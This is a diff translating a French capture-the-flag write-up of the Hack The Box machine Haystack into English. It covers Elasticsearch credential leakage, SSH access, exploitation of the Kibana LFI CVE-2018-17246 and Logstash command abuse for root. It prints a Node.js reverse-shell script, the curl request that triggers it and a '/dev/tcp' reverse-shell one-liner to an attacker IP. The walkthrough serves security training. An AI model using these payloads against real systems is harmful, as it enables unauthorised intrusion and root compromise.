@@ -36,21 +36,21 @@ layout:
 
 ## Reconnaissance: <a href="#reconnaissance" id="reconnaissance"></a>
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2336).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2337).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS --min-rate 5000 -vvv -Pn -n 10.10.10.115 -oG allPorts
@@ -58,15 +58,15 @@ nmap -p- --open -sS --min-rate 5000 -vvv -Pn -n 10.10.10.115 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2338).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (9200)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (9200)
 
 <figure><img src="../../../.gitbook/assets/image (2339).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p22,80,9200 10.10.10.115 -oN targeted
@@ -74,49 +74,49 @@ nmap -sCV -p22,80,9200 10.10.10.115 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2340).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/{49FF3A1D-8BE5-41CF-B2AE-BD2D00BE5923}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-## Analyse des Services Exposés
+## Analysis of Exposed Services
 
 ### Port 80 - Fuite d'Information
 
-**Extraction des Métadonnées avec ExifTool**
+**Extracting Metadata with ExifTool**
 
 <figure><img src="../../../.gitbook/assets/image (2341).png" alt="" width="563"><figcaption></figcaption></figure>
 
-En analysant l'image trouvée sur le serveur avec `strings`, nous découvrons une chaîne encodée en base64 :
+By analyzing the image found on the server with `strings`, we discover a base64 encoded string:
 
 `bGEgYWd1amEgZW4gZWwgcGFqYXIgZXMgImNsYXZlIg==`
 
 <figure><img src="../../../.gitbook/assets/image (2348).png" alt=""><figcaption></figcaption></figure>
 
-Une fois décodée, cette chaîne révèle le message suivant : _"la aguja en el pajar es 'clave'"_.
+Once decoded, this string reveals the following message: _"la aguja en el pajar es 'clave'"_.
 
 <figure><img src="../../../.gitbook/assets/image (2349).png" alt="" width="563"><figcaption></figcaption></figure>
 
 ### ElasticSearch - Fuite d'Informations
 
-#### Le port 9200 héberge ElasticSearch en version 6.4.2.
+#### Port 9200 hosts ElasticSearch version 6.4.2.
 
 <figure><img src="../../../.gitbook/assets/image (2346).png" alt="" width="563"><figcaption></figcaption></figure>
 
 {% hint style="info" %}
-Elasticsearch est un moteur de recherche et d'analyse en temps réel, utilisé pour indexer et rechercher rapidement de grands volumes de données. Il s'intègre dans le stack ELK pour offrir des fonctionnalités avancées de visualisation et d'analyse des données.
+Elasticsearch is a real-time search and analytics engine used to quickly index and search large volumes of data. It integrates into the ELK stack to provide advanced data visualization and analysis capabilities.
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/image (2342).png" alt=""><figcaption></figcaption></figure>
 
-En accédant à l'URL `/_cat/indices?`, nous obtenons une liste d'indices avec leurs UUID. Pour extraire le contenu d'un indice, nous utilisons l'URL suivante :
+By accessing the `/_cat/indices?` URL, we get a list of indices with their UUIDs. To extract the content of an index, we use the following URL:
 
 `http://haystack.htb:9200/<index>/_search?pretty=true&size=1000`
 
 <figure><img src="../../../.gitbook/assets/image (2350).png" alt=""><figcaption></figcaption></figure>
 
-**Filtrage des Données avec Curl**
+**Data Filtering with Curl**
 
-En utilisant l'indice `quotes` et en filtrant sur le mot clé _clave_, nous trouvons des informations pertinentes :
+Using the index `quotes` and filtering on the keyword _clave_, we find relevant information:
 
 ```bash
 curl -s -X GET "http://haystack.htb:9200/quotes/_search?pretty=true&size=1000" | jq | grep -Ei "clave"
@@ -124,9 +124,9 @@ curl -s -X GET "http://haystack.htb:9200/quotes/_search?pretty=true&size=1000" |
 
 <figure><img src="../../../.gitbook/assets/image (2351).png" alt=""><figcaption></figcaption></figure>
 
-**Décodage des Chaînes Encodées en base64**
+**Decoding Base64 Encoded Strings**
 
-Nous obtenons deux chaînes encodées en base64 qui, une fois décodées, révèlent les informations d'identification :
+We get two base64 encoded strings which, when decoded, reveal the identifying information:
 
 ```bash
 echo -n "cGFzczogc3BhbmlzaC5pcy5rZXk=" | base64 -d; echo
@@ -136,11 +136,11 @@ echo -n "dXNlcjogc2VjdXJpdHkg" | base64 -d; echo
 <figure><img src="../../../.gitbook/assets/image (2347).png" alt=""><figcaption></figcaption></figure>
 
 **Utilisateur :** `security`\
-**Mot de Passe :** `spanish.is.key`
+**Password:** `spanish.is.key`
 
-### Connexion SSH
+### SSH connection
 
-Avec les identifiants récupérés, nous nous connectons à la machine cible via SSH et accédons à l'utilisateur :
+With the retrieved credentials, we connect to the target machine via SSH and access the user:
 
 ```bash
 ssh security@10.10.10.115
@@ -152,7 +152,7 @@ ssh security@10.10.10.115
 
 <figure><img src="../../../.gitbook/assets/image (2353).png" alt="" width="520"><figcaption></figcaption></figure>
 
-**Une fois que vous avez accès au serveur Linux, voici les commandes à effectuer pour le traitement en terminal :**
+**Once you have access to the Linux server, here are the commands to perform for terminal processing:**
 
 ```bash
 script /dev/null -c bash
@@ -165,47 +165,47 @@ export SHELL=bash
 stty rows 44 columns 184
 ```
 
-**Cela permettra de travailler de manière beaucoup plus efficace et surtout plus confortable.**
+**This will allow you to work much more efficiently and, above all, more comfortably.**
 
 ## Privilege Escalation :
 
 ### Kibana (Redirection de port)
 
-**Étape 1 : Identification des ports ouverts**
+**Step 1: Identifying Open Ports**
 
-Tout d'abord, nous observons les ports ouverts en interne en utilisant la commande suivante :
+First, we observe the open ports internally using the following command:
 
 ```bash
 netstat -nltp
 ```
 
-Nous remarquons que le port **5601** attire notre attention.
+We notice that the port **5601** catches our attention.
 
 <figure><img src="../../../.gitbook/assets/image (1195).png" alt=""><figcaption></figcaption></figure>
 
-En effectuant une requête `curl` sur ce port, nous obtenons une page HTML de Kibana :
+By performing a `curl` request on this port, we obtain an HTML page from Kibana:
 
 {% hint style="info" %}
-**Kibana** est un logiciel de tableau de bord de visualisation de données disponible immédiatement pour Elasticsearch
+**Kibana** is an out-of-the-box data visualization dashboard software for Elasticsearch
 {% endhint %}
 
 <figure><img src="../../../.gitbook/assets/{05AA9A2D-D25F-4DC0-9821-C58BB7E41347}.png" alt=""><figcaption></figcaption></figure>
 
-**Étape 2 : Redirection de port pour l'accès à Kibana**
+**Step 2: Port forwarding for access to Kibana**
 
-Nous allons rediriger le port interne **5601** du serveur vers notre machine locale pour y accéder via notre navigateur. Cette redirection peut être réalisée via SSH avec la commande suivante :
+We will redirect the server's internal port **5601** to our local machine to access it via our browser. This redirection can be done via SSH with the following command:
 
 ```bash
 ssh -L 5601:127.0.0.1:5601 security@10.10.10.115 -N
 ```
 
-Cela redirige le port local 5601 de la machine cible vers le port 5601 de notre propre machine, permettant un accès direct
+This redirects the local port 5601 of the target machine to port 5601 of our own machine, allowing direct access
 
 <figure><img src="../../../.gitbook/assets/image (1196).png" alt=""><figcaption></figcaption></figure>
 
-**Étape 3 : Vérification de la version de Kibana**
+**Step 3: Checking Kibana version**
 
-En accédant à `http://localhost:5601/api/status`, nous observons le numéro de version de Kibana : **6.4.2**. Cette version est vulnérable à une attaque **Local File Inclusion (LFI)**, identifiée sous **CVE-2018-17246**.
+By accessing `http://localhost:5601/api/status`, we observe the Kibana version number: **6.4.2**. This version is vulnerable to a **Local File Inclusion (LFI)** attack, identified as **CVE-2018-17246**.
 
 <figure><img src="../../../.gitbook/assets/image (1197).png" alt=""><figcaption></figcaption></figure>
 
@@ -213,9 +213,9 @@ En accédant à `http://localhost:5601/api/status`, nous observons le numéro de
 
 {% embed url="https://github.com/mpgn/CVE-2018-17246" %}
 
-**Étape 4 : Exploitation de la vulnérabilité**
+**Step 4: Exploit the vulnerability**
 
-Pour exploiter cette vulnérabilité, nous allons créer un fichier JavaScript pour obtenir un shell inversé. Dans le répertoire `/tmp` de la machine cible, créez un fichier nommé `rev.js` avec le code suivant :
+To exploit this vulnerability, we will create a JavaScript file to achieve a reverse shell. In the `/tmp` directory of the target machine, create a file named `rev.js` with the following code:
 
 <pre class="language-javascript"><code class="lang-javascript"><strong>function(){
 </strong>    var net = require("net"),
@@ -231,31 +231,31 @@ Pour exploiter cette vulnérabilité, nous allons créer un fichier JavaScript p
 })();
 </code></pre>
 
-Ce script établira une connexion avec votre machine sur le port **443** pour ouvrir un shell.
+This script will establish a connection with your machine on port **443** to open a shell.
 
-**Étape 5 : Redirection de flux vers le fichier**
+**Step 5: Stream redirection to file**
 
-Ensuite, redirigez le flux vers le fichier `/dev/shm/rev.js` avec la commande suivante :
+Then redirect the stream to the `/dev/shm/rev.js` file with the following command:
 
 ```bash
 curl -s -X GET "http://localhost:5601/api/console/api_server?sense_version=@@SENSE_VERSION&apis=../../../../../../.../../../../dev/shm/rev.js"
 ```
 
-**Étape 6 : Écoute sur le port pour le shell inversé**
+**Step 6: Listen on port for reverse shell**
 
-Sur votre machine, démarrez un écouteur sur le port **443** pour capter le shell inversé :
+On your machine, start a listener on port **443** to catch the reverse shell:
 
 ```bash
 nc -nlvp 443
 ```
 
-Une fois connecté, vous aurez un shell sur la machine cible, permettant une élévation de privilèges.
+Once logged in, you will have a shell on the target machine, allowing privilege escalation.
 
 <figure><img src="../../../.gitbook/assets/image (1198).png" alt=""><figcaption></figcaption></figure>
 
 ## Abusing Logstash
 
-On recherche tous les fichiers accessibles avec l'utilisateur `kibana` :
+We search for all files accessible with the user `kibana`:
 
 ```bash
 find / -user kibana 2>/dev/null | grep -vE "usr|var|proc"
@@ -263,7 +263,7 @@ find / -user kibana 2>/dev/null | grep -vE "usr|var|proc"
 
 <figure><img src="../../../.gitbook/assets/image (1190).png" alt="" width="563"><figcaption></figcaption></figure>
 
-En accédant à Logstash, on découvre trois fichiers de configuration :
+By accessing Logstash, we discover three configuration files:
 
 * `filter.conf`
 * `input.conf`
@@ -272,20 +272,20 @@ En accédant à Logstash, on découvre trois fichiers de configuration :
 <figure><img src="../../../.gitbook/assets/image (1191).png" alt=""><figcaption></figcaption></figure>
 
 {% hint style="warning" %}
-En résumé, Logstash exécute une tâche cron qui vérifie toutes les 10 secondes si un fichier nommé `logstash_*` existe dans le répertoire `/opt/kibana/`. Si un fichier correspondant est trouvé et contient une commande avec un input spécifique, sous la forme :
+In summary, Logstash runs a cron job that checks every 10 seconds if a file named `logstash_*` exists in the `/opt/kibana/` directory. If a matching file is found and contains a command with a specific input, in the form:
 {% endhint %}
 
 `"message" => "Ejecutar\scomando\s:\s+%{GREEDYDATA:comando}"`
 
 <figure><img src="../../../.gitbook/assets/image (1192).png" alt=""><figcaption></figcaption></figure>
 
-Pour exploiter cette vulnérabilité, on crée un fichier nommé `logstash_exec` dans le répertoire `/opt/kibana/` avec le contenu suivant :
+To exploit this vulnerability, we create a file named `logstash_exec` in the `/opt/kibana/` directory with the following content:
 
 ```bash
 bash -i >& /dev/tcp/10.10.14.7/4444 0>&1
 ```
 
-Ensuite, on écoute sur le port 4444, et on obtient un accès root.
+Next, we listen on port 4444, and gain root access.
 
 <figure><img src="../../../.gitbook/assets/image (1193).png" alt=""><figcaption></figcaption></figure>
 
